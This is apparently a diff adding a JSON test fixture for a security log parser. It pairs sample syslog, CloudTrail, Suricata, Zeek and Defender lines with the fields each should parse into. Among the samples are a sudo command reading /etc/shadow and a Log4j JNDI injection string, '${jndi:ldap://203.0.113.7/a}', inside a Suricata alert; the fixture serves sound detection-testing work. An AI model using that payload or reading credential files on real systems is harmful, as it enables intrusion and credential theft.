@@ -1,0 +1,114 @@
+[
+ {
+  "label": "cisco ise CISE_Failed_Attempts: wrong password against AD",
+  "line": "<181>Jul  2 11:00:00 ise-psn01 CISE_Failed_Attempts 0000123456 1 0 2026-07-02 11:00:00.123 +00:00 0098765432 5400 NOTICE Failed-Attempt: Authentication failed, ConfigVersionId=142, Device IP Address=10.0.0.20, Device Port=1645, DestinationIPAddress=10.0.0.11, DestinationPort=1812, RadiusPacketType=AccessRequest, UserName=jdoe, Protocol=Radius, NetworkDeviceName=sw-access-07, User-Name=jdoe, NAS-IP-Address=10.0.0.20, NAS-Port=50107, Framed-IP-Address=10.1.2.33, Calling-Station-ID=00-50-56-AA-BB-CC, NAS-Port-Type=Ethernet, AuthenticationMethod=MSCHAPV2, FailureReason=24408 User authentication against Active Directory failed since user has entered the wrong password, SelectedAccessService=Default Network Access, Step=11001, Step=24408, Response={RadiusPacketType=AccessReject; },",
+  "wantSourceIp": "10.0.0.20",
+  "wantFields": {
+   "parserUsed": "radius",
+   "user": "jdoe",
+   "action": "login_failed",
+   "level": "warn",
+   "hostname": "ise-psn01",
+   "category": "authentication",
+   "port": 1812
+  }
+ },
+ {
+  "label": "watchguard firebox: outbound SMB denied",
+  "line": "<140>Jul  2 11:00:00 FB-M370 firewall: msg_id=\"3000-0148\" Deny 1-Trusted 0-External 52 tcp 20 127 10.1.2.33 203.0.113.7 51234 445 offset 8 S 3912345678 win 64240 (Outgoing-SMB-Block-00)",
+  "wantSourceIp": "10.1.2.33",
+  "wantFields": {
+   "parserUsed": "watchguard",
+   "action": "block",
+   "level": "warn",
+   "hostname": "FB-M370",
+   "category": "firewall",
+   "destinationIp": "203.0.113.7",
+   "port": 445
+  }
+ },
+ {
+  "label": "aws cloudtrail: console sign-in failure",
+  "line": "{\"eventVersion\":\"1.08\",\"userIdentity\":{\"type\":\"IAMUser\",\"principalId\":\"AIDAEXAMPLEID\",\"accountId\":\"111122223333\",\"accessKeyId\":\"\",\"userName\":\"jdoe\"},\"eventTime\":\"2026-07-02T11:00:00Z\",\"eventSource\":\"signin.amazonaws.com\",\"eventName\":\"ConsoleLogin\",\"awsRegion\":\"us-east-1\",\"sourceIPAddress\":\"203.0.113.7\",\"userAgent\":\"Mozilla/5.0 (Windows NT 10.0; Win64; x64)\",\"errorMessage\":\"Failed authentication\",\"requestParameters\":null,\"responseElements\":{\"ConsoleLogin\":\"Failure\"},\"additionalEventData\":{\"LoginTo\":\"https://console.aws.amazon.com/console/home\",\"MobileVersion\":\"No\",\"MFAUsed\":\"No\"},\"eventID\":\"5c9d1f6e-1111-2222-3333-444455556666\",\"readOnly\":false,\"eventType\":\"AwsConsoleSignIn\",\"managementEvent\":true,\"recipientAccountId\":\"111122223333\",\"eventCategory\":\"Management\"}",
+  "wantSourceIp": "203.0.113.7",
+  "wantFields": {
+   "parserUsed": "cloudtrail",
+   "user": "jdoe",
+   "action": "ConsoleLogin",
+   "level": "warn",
+   "category": "authentication"
+  }
+ },
+ {
+  "label": "aws security hub ASFF finding: public S3 bucket",
+  "line": "{\"SchemaVersion\":\"2018-10-08\",\"Id\":\"arn:aws:securityhub:us-east-1:111122223333:subscription/aws-foundational-security-best-practices/v/1.0.0/S3.2/finding/5c9d1f6e\",\"ProductArn\":\"arn:aws:securityhub:us-east-1::product/aws/securityhub\",\"ProductName\":\"Security Hub\",\"CompanyName\":\"AWS\",\"Region\":\"us-east-1\",\"GeneratorId\":\"aws-foundational-security-best-practices/v/1.0.0/S3.2\",\"AwsAccountId\":\"111122223333\",\"Types\":[\"Software and Configuration Checks/Industry and Regulatory Standards/AWS-Foundational-Security-Best-Practices\"],\"FirstObservedAt\":\"2026-07-02T10:00:00.000Z\",\"LastObservedAt\":\"2026-07-02T11:00:00.000Z\",\"CreatedAt\":\"2026-07-02T10:00:00.000Z\",\"UpdatedAt\":\"2026-07-02T11:00:00.000Z\",\"Severity\":{\"Product\":70,\"Label\":\"HIGH\",\"Normalized\":70,\"Original\":\"HIGH\"},\"Title\":\"S3.2 S3 buckets should prohibit public read access\",\"Description\":\"This AWS control checks whether your S3 buckets allow public read access.\",\"Remediation\":{\"Recommendation\":{\"Text\":\"Block public access.\",\"Url\":\"https://docs.aws.amazon.com/console/securityhub/S3.2/remediation\"}},\"Resources\":[{\"Type\":\"AwsS3Bucket\",\"Id\":\"arn:aws:s3:::contoso-payroll-exports\",\"Partition\":\"aws\",\"Region\":\"us-east-1\"}],\"Compliance\":{\"Status\":\"FAILED\",\"SecurityControlId\":\"S3.2\"},\"WorkflowState\":\"NEW\",\"Workflow\":{\"Status\":\"NEW\"},\"RecordState\":\"ACTIVE\"}",
+  "wantFields": {
+   "parserUsed": "aws-security-hub",
+   "level": "error",
+   "category": "cloud_security"
+  }
+ },
+ {
+  "label": "openssh: failed password for an invalid user",
+  "line": "<38>Jul  2 11:00:00 web01 sshd[20311]: Failed password for invalid user oracle from 203.0.113.7 port 51234 ssh2",
+  "wantSourceIp": "203.0.113.7",
+  "wantFields": {
+   "parserUsed": "syslog3164_auth",
+   "user": "oracle",
+   "action": "login_failed",
+   "level": "warn",
+   "hostname": "web01",
+   "category": "authentication",
+   "port": 51234
+  }
+ },
+ {
+  "label": "sudo: reading /etc/shadow as root",
+  "line": "<85>Jul  2 11:00:00 web01 sudo:     jdoe : TTY=pts/0 ; PWD=/home/jdoe ; USER=root ; COMMAND=/usr/bin/cat /etc/shadow",
+  "wantFields": {
+   "parserUsed": "syslog3164_auth",
+   "user": "jdoe",
+   "action": "sudo: /usr/bin/cat /etc/shadow",
+   "level": "info",
+   "hostname": "web01",
+   "category": "authentication"
+  }
+ },
+ {
+  "label": "suricata eve alert: Log4j exploit blocked",
+  "line": "{\"timestamp\":\"2026-07-02T11:00:00.123456+0000\",\"flow_id\":1234567890123456,\"in_iface\":\"eth0\",\"event_type\":\"alert\",\"src_ip\":\"203.0.113.7\",\"src_port\":51234,\"dest_ip\":\"10.2.3.4\",\"dest_port\":443,\"proto\":\"TCP\",\"alert\":{\"action\":\"blocked\",\"gid\":1,\"signature_id\":2034647,\"rev\":3,\"signature\":\"ET EXPLOIT Apache log4j RCE Attempt (http ldap) (CVE-2021-44228)\",\"category\":\"Attempted Administrator Privilege Gain\",\"severity\":1,\"metadata\":{\"cve\":[\"CVE_2021_44228\"]}},\"http\":{\"hostname\":\"app.contoso.com\",\"url\":\"/api/login\",\"http_user_agent\":\"${jndi:ldap://203.0.113.7/a}\",\"http_method\":\"GET\",\"protocol\":\"HTTP/1.1\",\"status\":403,\"length\":0},\"app_proto\":\"http\"}",
+  "wantSourceIp": "203.0.113.7",
+  "wantFields": {
+   "parserUsed": "suricata",
+   "action": "block",
+   "level": "error",
+   "category": "ids",
+   "destinationIp": "10.2.3.4",
+   "port": 443
+  }
+ },
+ {
+  "label": "zeek conn.log json: long outbound session to port 4444",
+  "line": "{\"ts\":1782990000.123456,\"uid\":\"CHhAvVGS1DHFjwGM9\",\"id.orig_h\":\"10.1.2.33\",\"id.orig_p\":51234,\"id.resp_h\":\"203.0.113.7\",\"id.resp_p\":4444,\"proto\":\"tcp\",\"service\":\"-\",\"duration\":3600.5,\"orig_bytes\":88213,\"resp_bytes\":1024,\"conn_state\":\"SF\",\"local_orig\":true,\"local_resp\":false,\"missed_bytes\":0,\"history\":\"ShADadFf\",\"orig_pkts\":120,\"orig_ip_bytes\":93013,\"resp_pkts\":40,\"resp_ip_bytes\":2624}",
+  "wantSourceIp": "10.1.2.33",
+  "wantFields": {
+   "parserUsed": "parseZeekJson",
+   "action": "SF",
+   "level": "info",
+   "category": "network",
+   "destinationIp": "203.0.113.7",
+   "port": 4444
+  }
+ },
+ {
+  "label": "windows defender antivirus 1116 as text: Mimikatz detected",
+  "line": "<12>Jul  2 11:00:00 WIN07 Microsoft-Windows-Windows Defender: 1116 Microsoft Defender Antivirus has detected malware or other potentially unwanted software. Name: HackTool:Win32/Mimikatz.D ID: 2147729891 Severity: High Category: Tool Path: file:_C:\\Users\\jdoe\\Downloads\\mimikatz.exe Detection Origin: Local machine Detection Type: Concrete Detection Source: Real-Time Protection User: CORP\\jdoe Process Name: C:\\Windows\\explorer.exe",
+  "wantFields": {
+   "parserUsed": "windows",
+   "user": "jdoe",
+   "level": "error",
+   "hostname": "WIN07",
+   "category": "endpoint"
+  }
+ }
+]
